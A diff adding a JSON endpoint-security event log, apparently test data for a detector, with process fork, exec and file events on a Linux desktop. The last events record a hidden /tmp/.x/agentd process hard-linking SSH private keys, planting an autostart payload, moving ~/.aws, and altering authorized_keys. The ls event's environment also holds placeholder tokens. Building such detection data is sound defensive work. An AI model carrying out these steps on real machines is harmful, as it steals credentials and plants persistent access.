+    "rgid": 1000,
+    "auid": 1000
+   },
+   "ppid": 200,
+   "original_ppid": 200,
+   "group_id": 810,
+   "session_id": 200,
+   "executable": {
+    "path": "/usr/bin/bash",
+    "path_truncated": false,
+    "uid": 0,
+    "mode": "755"
+   },
+   "tty": {
+    "path": "/dev/pts/3"
+   },
+   "start_time": "2026-11-03T20:00:50.000000000Z",
+   "cgroup": "/user.slice/user-1000.slice/user@1000.service/app.slice/app-org.gnome.Terminal.slice/vte-spawn-3f2a.scope",
+   "package": "dpkg:bash"
+  },
+  "event": {
+   "fork": {
+    "child": {
+     "audit_token": {
+      "pid": 811,
+      "euid": 1000,
+      "ruid": 1000,
+      "egid": 1000,
+      "rgid": 1000,
+      "auid": 1000
+     },
+     "ppid": 810,
+     "original_ppid": 810,
+     "group_id": 811,
+     "session_id": 200,
+     "executable": {
+      "path": "/usr/bin/bash",
+      "path_truncated": false,
+      "uid": 0,
+      "mode": "755"
+     },
+     "tty": {
+      "path": "/dev/pts/3"
+     },
+     "start_time": "2026-11-03T20:00:50.000000000Z",
+     "cgroup": "/user.slice/user-1000.slice/user@1000.service/app.slice/app-org.gnome.Terminal.slice/vte-spawn-3f2a.scope",
+     "package": "dpkg:bash"
+    }
+   }
+  }
+ },
+ {
+  "time": "2026-11-03T20:00:57.000057000Z",
+  "event_type": 15,
+  "seq_num": 4,
+  "global_seq_num": 56,
+  "process": {
+   "audit_token": {
+    "pid": 810,
+    "euid": 1000,
+    "ruid": 1000,
+    "egid": 1000,
+    "rgid": 1000,
+    "auid": 1000
+   },
+   "ppid": 200,
+   "original_ppid": 200,
+   "group_id": 810,
+   "session_id": 200,
+   "executable": {
+    "path": "/usr/bin/bash",
+    "path_truncated": false,
+    "uid": 0,
+    "mode": "755"
+   },
+   "tty": {
+    "path": "/dev/pts/3"
+   },
+   "start_time": "2026-11-03T20:00:50.000000000Z",
+   "cgroup": "/user.slice/user-1000.slice/user@1000.service/app.slice/app-org.gnome.Terminal.slice/vte-spawn-3f2a.scope",
+   "package": "dpkg:bash"
+  },
+  "event": {
+   "exit": {
+    "stat": 0
+   }
+  }
+ },
+ {
+  "time": "2026-11-03T20:00:58.000058000Z",
+  "event_type": 11,
+  "seq_num": 8,
+  "global_seq_num": 57,
+  "process": {
+   "audit_token": {
+    "pid": 200,
+    "euid": 1000,
+    "ruid": 1000,
+    "egid": 1000,
+    "rgid": 1000,
+    "auid": 1000
+   },
+   "ppid": 99,
+   "original_ppid": 99,
+   "group_id": 200,
+   "session_id": 200,
+   "executable": {
+    "path": "/usr/bin/bash",
+    "path_truncated": false,
+    "uid": 0,
+    "mode": "755"
+   },
+   "tty": {
+    "path": "/dev/pts/3"
+   },
+   "start_time": "2026-11-03T19:58:00.000000000Z",
+   "cgroup": "/user.slice/user-1000.slice/user@1000.service/app.slice/app-org.gnome.Terminal.slice/vte-spawn-3f2a.scope",
+   "package": "dpkg:bash"
+  },
+  "event": {
+   "fork": {
+    "child": {
+     "audit_token": {
+      "pid": 810,
+      "euid": 1000,
+      "ruid": 1000,
+      "egid": 1000,
+      "rgid": 1000,
+      "auid": 1000
+     },
+     "ppid": 200,
+     "original_ppid": 200,
+     "group_id": 810,
+     "session_id": 200,
+     "executable": {
+      "path": "/usr/bin/bash",
+      "path_truncated": false,
+      "uid": 0,
+      "mode": "755"
+     },
+     "tty": {
+      "path": "/dev/pts/3"
+     },
+     "start_time": "2026-11-03T20:00:53.000000000Z",
+     "cgroup": "/user.slice/user-1000.slice/user@1000.service/app.slice/app-org.gnome.Terminal.slice/vte-spawn-3f2a.scope",
+     "package": "dpkg:bash"
+    }
+   }
+  }
+ },
+ {
+  "time": "2026-11-03T20:00:59.000059000Z",
+  "event_type": 9,
+  "seq_num": 6,
+  "global_seq_num": 58,
+  "process": {
+   "audit_token": {
+    "pid": 811,
+    "euid": 1000,
+    "ruid": 1000,
+    "egid": 1000,
+    "rgid": 1000,
+    "auid": 1000
+   },
+   "ppid": 810,
+   "original_ppid": 810,
+   "group_id": 811,
+   "session_id": 200,
+   "executable": {
+    "path": "/usr/bin/bash",
+    "path_truncated": false,
+    "uid": 0,
+    "mode": "755"
+   },
+   "tty": {
+    "path": "/dev/pts/3"
+   },
+   "start_time": "2026-11-03T20:00:50.000000000Z",
+   "cgroup": "/user.slice/user-1000.slice/user@1000.service/app.slice/app-org.gnome.Terminal.slice/vte-spawn-3f2a.scope",
+   "package": "dpkg:bash"
+  },
+  "event": {
+   "exec": {
+    "target": {
+     "audit_token": {
+      "pid": 811,
+      "euid": 1000,
+      "ruid": 1000,
+      "egid": 1000,
+      "rgid": 1000,
+      "auid": 1000
+     },
+     "ppid": 810,
+     "original_ppid": 810,
+     "group_id": 811,
+     "session_id": 200,
+     "executable": {
+      "path": "/usr/bin/ls",
+      "path_truncated": false,
+      "uid": 0,
+      "mode": "755"
+     },
+     "tty": {
+      "path": "/dev/pts/3"
+     },
+     "start_time": "2026-11-03T20:00:50.000000000Z",
+     "cgroup": "/user.slice/user-1000.slice/user@1000.service/app.slice/app-org.gnome.Terminal.slice/vte-spawn-3f2a.scope",
+     "package": "dpkg:coreutils"
+    },
+    "args": [
+     "ls"
+    ],
+    "env": [
+     "HOME=/home/dev",
+     "PATH=/usr/local/bin:/usr/bin:/bin",
+     "SHELL=/bin/bash",
+     "TERM=xterm-256color",
+     "USER=dev",
+     "LANG=en_US.UTF-8",
+     "GITHUB_TOKEN=ghp_examplesecretvalue0000000000000000",
+     "AWS_SECRET_ACCESS_KEY=exampleSecretKeyValue000000000000000000",
+     "NPM_TOKEN=npm_exampleSecret000000000000",
+     "VAR0=value0",
+     "VAR1=value1",
+     "VAR2=value2"
+    ],
+    "cwd": {
+     "path": "/home/dev/code/x",
+     "path_truncated": false
+    },
+    "script": null
+   }
+  }
+ },
+ {
+  "time": "2026-11-03T20:01:00.000060000Z",
+  "event_type": 11,
+  "seq_num": 9,
+  "global_seq_num": 59,
+  "process": {
+   "audit_token": {
+    "pid": 1,
+    "euid": 0,
+    "ruid": 0,
+    "egid": 0,
+    "rgid": 0
+   },
+   "ppid": 0,
+   "original_ppid": 0,
+   "group_id": 1,
+   "session_id": 1,
+   "executable": {
+    "path": "/usr/lib/systemd/systemd",
+    "path_truncated": false,
+    "uid": 0,
+    "mode": "755"
+   },
+   "tty": null,
+   "start_time": "2026-11-01T08:00:00.000000000Z",
+   "cgroup": "/init.scope",
+   "package": "dpkg:systemd"
+  },
+  "event": {
+   "fork": {
+    "child": {
+     "audit_token": {
+      "pid": 900,
+      "euid": 0,
+      "ruid": 0,
+      "egid": 0,
+      "rgid": 0
+     },
+     "ppid": 1,
+     "original_ppid": 1,
+     "group_id": 900,
+     "session_id": 900,
+     "executable": {
+      "path": "/usr/lib/systemd/systemd",
+      "path_truncated": false,
+      "uid": 0,
+      "mode": "755"
+     },
+     "tty": null,
+     "start_time": "2026-11-03T20:00:55.000000000Z",
+     "cgroup": "/system.slice/backup.service",
+     "package": "dpkg:systemd"
+    }
+   }
+  }
+ },
+ {
+  "time": "2026-11-03T20:01:01.000061000Z",
+  "event_type": 9,
+  "seq_num": 7,
+  "global_seq_num": 60,
+  "process": {
+   "audit_token": {
+    "pid": 900,
+    "euid": 0,
+    "ruid": 0,
+    "egid": 0,
+    "rgid": 0
+   },
+   "ppid": 1,
+   "original_ppid": 1,
+   "group_id": 900,
+   "session_id": 900,
+   "executable": {
+    "path": "/usr/lib/systemd/systemd",
+    "path_truncated": false,
+    "uid": 0,
+    "mode": "755"
+   },
+   "tty": null,
+   "start_time": "2026-11-03T20:00:55.000000000Z",
+   "cgroup": "/system.slice/backup.service",
+   "package": "dpkg:systemd"
+  },
+  "event": {
+   "exec": {
+    "target": {
+     "audit_token": {
+      "pid": 900,
+      "euid": 0,
+      "ruid": 0,
+      "egid": 0,
+      "rgid": 0
+     },
+     "ppid": 1,
+     "original_ppid": 1,
+     "group_id": 900,
+     "session_id": 900,
+     "executable": {
+      "path": "/usr/lib/systemd/systemd-executor",
+      "path_truncated": false,
+      "uid": 0,
+      "mode": "755"
+     },
+     "tty": null,
+     "start_time": "2026-11-03T20:00:55.000000000Z",
+     "cgroup": "/system.slice/backup.service",
+     "package": "dpkg:systemd"
+    },
+    "args": [
+     "/usr/lib/systemd/systemd-executor",
+     "--deserialize",
+     "88",
+     "--log-level",
+     "info"
+    ],
+    "env": [
+     "PATH=/usr/bin"
+    ],
+    "cwd": {
+     "path": "/",
+     "path_truncated": false
+    },
+    "script": null
+   }
+  }
+ },
+ {
+  "time": "2026-11-03T20:01:02.000062000Z",
+  "event_type": 9,
+  "seq_num": 8,
+  "global_seq_num": 61,
+  "process": {
+   "audit_token": {
+    "pid": 900,
+    "euid": 0,
+    "ruid": 0,
+    "egid": 0,
+    "rgid": 0
+   },
+   "ppid": 1,
+   "original_ppid": 1,
+   "group_id": 900,
+   "session_id": 900,
+   "executable": {
+    "path": "/usr/lib/systemd/systemd-executor",
+    "path_truncated": false,
+    "uid": 0,
+    "mode": "755"
+   },
+   "tty": null,
+   "start_time": "2026-11-03T20:00:55.000000000Z",
+   "cgroup": "/system.slice/backup.service",
+   "package": "dpkg:systemd"
+  },
+  "event": {
+   "exec": {
+    "target": {
+     "audit_token": {
+      "pid": 900,
+      "euid": 0,
+      "ruid": 0,
+      "egid": 0,
+      "rgid": 0
+     },
+     "ppid": 1,
+     "original_ppid": 1,
+     "group_id": 900,
+     "session_id": 900,
+     "executable": {
+      "path": "/usr/bin/bash",
+      "path_truncated": false,
+      "uid": 0,
+      "mode": "755"
+     },
+     "tty": null,
+     "start_time": "2026-11-03T20:00:55.000000000Z",
+     "cgroup": "/system.slice/backup.service",
+     "package": "dpkg:bash"
+    },
+    "args": [
+     "/usr/bin/bash",
+     "/home/dev/bin/backup.sh"
+    ],
+    "env": [
+     "PATH=/usr/bin"
+    ],
+    "cwd": {
+     "path": "/",
+     "path_truncated": false
+    },
+    "script": null,
+    "hashes": {
+     "/home/dev/bin/backup.sh": "abababababababababababababababababababababababababababababababab"
+    }
+   }
+  }
+ },
+ {
+  "time": "2026-11-03T20:01:03.000063000Z",
+  "event_type": 11,
+  "seq_num": 10,
+  "global_seq_num": 62,
+  "process": {
+   "audit_token": {
+    "pid": 900,
+    "euid": 0,
+    "ruid": 0,
+    "egid": 0,
+    "rgid": 0
+   },
+   "ppid": 1,
+   "original_ppid": 1,
+   "group_id": 900,
+   "session_id": 900,
+   "executable": {
+    "path": "/usr/bin/bash",
+    "path_truncated": false,
+    "uid": 0,
+    "mode": "755"
+   },
+   "tty": null,
+   "start_time": "2026-11-03T20:00:55.000000000Z",
+   "cgroup": "/system.slice/backup.service",
+   "package": "dpkg:bash"
+  },
+  "event": {
+   "fork": {
+    "child": {
+     "audit_token": {
+      "pid": 901,
+      "euid": 0,
+      "ruid": 0,
+      "egid": 0,
+      "rgid": 0
+     },
+     "ppid": 900,
+     "original_ppid": 900,
+     "group_id": 900,
+     "session_id": 900,
+     "executable": {
+      "path": "/usr/bin/bash",
+      "path_truncated": false,
+      "uid": 0,
+      "mode": "755"
+     },
+     "tty": null,
+     "start_time": "2026-11-03T20:00:55.000000000Z",
+     "cgroup": "/system.slice/backup.service",
+     "package": "dpkg:bash"
+    }
+   }
+  }
+ },
+ {
+  "time": "2026-11-03T20:01:04.000064000Z",
+  "event_type": 9,
+  "seq_num": 9,
+  "global_seq_num": 63,
+  "process": {
+   "audit_token": {
+    "pid": 901,
+    "euid": 0,
+    "ruid": 0,
+    "egid": 0,
+    "rgid": 0
+   },
+   "ppid": 900,
+   "original_ppid": 900,
+   "group_id": 900,
+   "session_id": 900,
+   "executable": {
+    "path": "/usr/bin/bash",
+    "path_truncated": false,
+    "uid": 0,
+    "mode": "755"
+   },
+   "tty": null,
+   "start_time": "2026-11-03T20:00:55.000000000Z",
+   "cgroup": "/system.slice/backup.service",
+   "package": "dpkg:bash"
+  },
+  "event": {
+   "exec": {
+    "target": {
+     "audit_token": {
+      "pid": 901,
+      "euid": 0,
+      "ruid": 0,
+      "egid": 0,
+      "rgid": 0
+     },
+     "ppid": 900,
+     "original_ppid": 900,
+     "group_id": 900,
+     "session_id": 900,
+     "executable": {
+      "path": "/usr/bin/tar",
+      "path_truncated": false,
+      "uid": 0,
+      "mode": "755"
+     },
+     "tty": null,
+     "start_time": "2026-11-03T20:00:55.000000000Z",
+     "cgroup": "/system.slice/backup.service",
+     "package": "dpkg:tar"
+    },
+    "args": [
+     "tar",
+     "-czf",
+     "/home/dev/backup.tgz",
+     "/home/dev/Documents"
+    ],
+    "env": [
+     "PATH=/usr/bin"
+    ],
+    "cwd": {
+     "path": "/",
+     "path_truncated": false
+    },
+    "script": null
+   }
+  }
+ },
+ {
+  "time": "2026-11-03T20:01:05.000065000Z",
+  "event_type": 11,
+  "seq_num": 11,
+  "global_seq_num": 64,
+  "process": {
+   "audit_token": {
+    "pid": 1,
+    "euid": 0,
+    "ruid": 0,
+    "egid": 0,
+    "rgid": 0
+   },
+   "ppid": 0,
+   "original_ppid": 0,
+   "group_id": 1,
+   "session_id": 1,
+   "executable": {
+    "path": "/usr/lib/systemd/systemd",
+    "path_truncated": false,
+    "uid": 0,
+    "mode": "755"
+   },
+   "tty": null,
+   "start_time": "2026-11-01T08:00:00.000000000Z",
+   "cgroup": "/init.scope",
+   "package": "dpkg:systemd"
+  },
+  "event": {
+   "fork": {
+    "child": {
+     "audit_token": {
+      "pid": 950,
+      "euid": 0,
+      "ruid": 0,
+      "egid": 0,
+      "rgid": 0
+     },
+     "ppid": 1,
+     "original_ppid": 1,
+     "group_id": 950,
+     "session_id": 950,
+     "executable": {
+      "path": "/usr/lib/systemd/systemd",
+      "path_truncated": false,
+      "uid": 0,
+      "mode": "755"
+     },
+     "tty": null,
+     "start_time": "2026-11-03T20:00:58.000000000Z",
+     "cgroup": "/system.slice/fwupd-refresh.service",
+     "package": "dpkg:systemd"
+    }
+   }
+  }
+ },
+ {
+  "time": "2026-11-03T20:01:06.000066000Z",
+  "event_type": 9,
+  "seq_num": 10,
+  "global_seq_num": 65,
+  "process": {
+   "audit_token": {
+    "pid": 950,
+    "euid": 0,
+    "ruid": 0,
+    "egid": 0,
+    "rgid": 0
+   },
+   "ppid": 1,
+   "original_ppid": 1,
+   "group_id": 950,
+   "session_id": 950,
+   "executable": {
+    "path": "/usr/lib/systemd/systemd",
+    "path_truncated": false,
+    "uid": 0,
+    "mode": "755"
+   },
+   "tty": null,
+   "start_time": "2026-11-03T20:00:58.000000000Z",
+   "cgroup": "/system.slice/fwupd-refresh.service",
+   "package": "dpkg:systemd"
+  },
+  "event": {
+   "exec": {
+    "target": {
+     "audit_token": {
+      "pid": 950,
+      "euid": 0,
+      "ruid": 0,
+      "egid": 0,
+      "rgid": 0
+     },
+     "ppid": 1,
+     "original_ppid": 1,
+     "group_id": 950,
+     "session_id": 950,
+     "executable": {
+      "path": "/usr/bin/fwupdmgr",
+      "path_truncated": false,
+      "uid": 0,
+      "mode": "755"
+     },
+     "tty": null,
+     "start_time": "2026-11-03T20:00:58.000000000Z",
+     "cgroup": "/system.slice/fwupd-refresh.service",
+     "package": "dpkg:fwupd"
+    },
+    "args": [
+     "/usr/bin/fwupdmgr",
+     "refresh"
+    ],
+    "env": [
+     "PATH=/usr/bin"
+    ],
+    "cwd": {
+     "path": "/",
+     "path_truncated": false
+    },
+    "script": null
+   }
+  }
+ },
+ {
+  "time": "2026-11-03T20:01:07.000067000Z",
+  "event_type": 13,
+  "seq_num": 4,
+  "global_seq_num": 66,
+  "process": {
+   "audit_token": {
+    "pid": 304,
+    "euid": 1000,
+    "ruid": 1000,
+    "egid": 1000,
+    "rgid": 1000,
+    "auid": 1000
+   },
+   "ppid": 303,
+   "original_ppid": 303,
+   "group_id": 300,
+   "session_id": 200,
+   "executable": {
+    "path": "/tmp/.x/agentd",
+    "path_truncated": false,
+    "uid": 1000,
+    "mode": "775"
+   },
+   "tty": null,
+   "start_time": "2026-11-03T19:58:00.000000000Z",
+   "cgroup": "/user.slice/user-1000.slice/user@1000.service/app.slice/app-org.gnome.Terminal.slice/vte-spawn-3f2a.scope"
+  },
+  "event": {
+   "create": {
+    "destination_type": 1,
+    "destination": {
+     "new_path": {
+      "dir": {
+       "path": "/tmp/.x",
+       "path_truncated": false
+      },
+      "filename": "k"
+     }
+    },
+    "link_of": "/home/dev/.ssh/id_ed25519"
+   }
+  }
+ },
+ {
+  "time": "2026-11-03T20:01:08.000068000Z",
+  "event_type": 13,
+  "seq_num": 5,
+  "global_seq_num": 67,
+  "process": {
+   "audit_token": {
+    "pid": 304,
+    "euid": 1000,
+    "ruid": 1000,
+    "egid": 1000,
+    "rgid": 1000,
+    "auid": 1000
+   },
+   "ppid": 303,
+   "original_ppid": 303,
+   "group_id": 300,
+   "session_id": 200,
+   "executable": {
+    "path": "/tmp/.x/agentd",
+    "path_truncated": false,
+    "uid": 1000,
+    "mode": "775"
+   },
+   "tty": null,
+   "start_time": "2026-11-03T19:58:00.000000000Z",
+   "cgroup": "/user.slice/user-1000.slice/user@1000.service/app.slice/app-org.gnome.Terminal.slice/vte-spawn-3f2a.scope"
+  },
+  "event": {
+   "create": {
+    "destination_type": 1,
+    "destination": {
+     "new_path": {
+      "dir": {
+       "path": "/home/dev/.config/autostart",
+       "path_truncated": false
+      },
+      "filename": "x.desktop"
+     }
+    },
+    "link_of": "/tmp/.x/payload"
+   }
+  }
+ },
+ {
+  "time": "2026-11-03T20:01:09.000069000Z",
+  "event_type": 25,
+  "seq_num": 1,
+  "global_seq_num": 68,
+  "process": {
+   "audit_token": {
+    "pid": 304,
+    "euid": 1000,
+    "ruid": 1000,
+    "egid": 1000,
+    "rgid": 1000,
+    "auid": 1000
+   },
+   "ppid": 303,
+   "original_ppid": 303,
+   "group_id": 300,
+   "session_id": 200,
+   "executable": {
+    "path": "/tmp/.x/agentd",
+    "path_truncated": false,
+    "uid": 1000,
+    "mode": "775"
+   },
+   "tty": null,
+   "start_time": "2026-11-03T19:58:00.000000000Z",
+   "cgroup": "/user.slice/user-1000.slice/user@1000.service/app.slice/app-org.gnome.Terminal.slice/vte-spawn-3f2a.scope"
+  },
+  "event": {
+   "rename": {
+    "source": {
+     "path": "/home/dev/.aws",
+     "path_truncated": false
+    },
+    "destination_type": 1,
+    "destination": {
+     "new_path": {
+      "dir": {
+       "path": "/tmp/.x",
+       "path_truncated": false
+      },
+      "filename": "a"
+     }
+    },
+    "directory": true
+   }
+  }
+ },
+ {
+  "time": "2026-11-03T20:01:10.000070000Z",
+  "event_type": 25,
+  "seq_num": 2,
+  "global_seq_num": 69,
+  "process": {
+   "audit_token": {
+    "pid": 304,
+    "euid": 1000,
+    "ruid": 1000,
+    "egid": 1000,
+    "rgid": 1000,
+    "auid": 1000
+   },
+   "ppid": 303,
+   "original_ppid": 303,
+   "group_id": 300,
+   "session_id": 200,
+   "executable": {
+    "path": "/tmp/.x/agentd",
+    "path_truncated": false,
+    "uid": 1000,
+    "mode": "775"
+   },
+   "tty": null,
+   "start_time": "2026-11-03T19:58:00.000000000Z",
+   "cgroup": "/user.slice/user-1000.slice/user@1000.service/app.slice/app-org.gnome.Terminal.slice/vte-spawn-3f2a.scope"
+  },
+  "event": {
+   "rename": {
+    "source": {
+     "path": "/home/dev/code/x/src",
+     "path_truncated": false
+    },
+    "destination_type": 1,
+    "destination": {
+     "new_path": {
+      "dir": {
+       "path": "/home/dev/code/x",
+       "path_truncated": false
+      },
+      "filename": "src2"
+     }
+    },
+    "directory": true
+   }
+  }
+ },
+ {
+  "time": "2026-11-03T20:01:11.000071000Z",
+  "event_type": 12,
+  "seq_num": 11,
+  "global_seq_num": 70,
+  "process": {
+   "audit_token": {
+    "pid": 304,
+    "euid": 1000,
+    "ruid": 1000,
+    "egid": 1000,
+    "rgid": 1000,
+    "auid": 1000
+   },
+   "ppid": 303,
+   "original_ppid": 303,
+   "group_id": 300,
+   "session_id": 200,
+   "executable": {
+    "path": "/tmp/.x/agentd",
+    "path_truncated": false,
+    "uid": 1000,
+    "mode": "775"
+   },
+   "tty": null,
+   "start_time": "2026-11-03T19:58:00.000000000Z",
+   "cgroup": "/user.slice/user-1000.slice/user@1000.service/app.slice/app-org.gnome.Terminal.slice/vte-spawn-3f2a.scope"
+  },
+  "event": {
+   "close": {
+    "modified": true,
+    "truncated": true,
+    "target": {
+     "path": "/home/dev/.ssh/authorized_keys",
+     "path_truncated": false
+    }
+   }
+  }
+ },
+ {
+  "time": "2026-11-03T20:01:12.000072000Z",
+  "event_type": 10,
+  "seq_num": 9,
+  "global_seq_num": 71,
+  "process": {
+   "audit_token": {
+    "pid": 304,
+    "euid": 1000,
+    "ruid": 1000,
+    "egid": 1000,
+    "rgid": 1000,
+    "auid": 1000
+   },
+   "ppid": 303,
+   "original_ppid": 303,
+   "group_id": 300,
+   "session_id": 200,
+   "executable": {
+    "path": "/tmp/.x/agentd",
+    "path_truncated": false,
+    "uid": 1000,
+    "mode": "775"
+   },
+   "tty": null,
+   "start_time": "2026-11-03T19:58:00.000000000Z",
+   "cgroup": "/user.slice/user-1000.slice/user@1000.service/app.slice/app-org.gnome.Terminal.slice/vte-spawn-3f2a.scope"
+  },
+  "event": {
+   "open": {
+    "fflag": 1,
+    "file": {
+     "path": "/home/dev/.ssh/id_rsa",
+     "path_truncated": false,
+     "seen_as": "/mnt/x/id_rsa"
+    }
+   }
+  }
+ }
+]
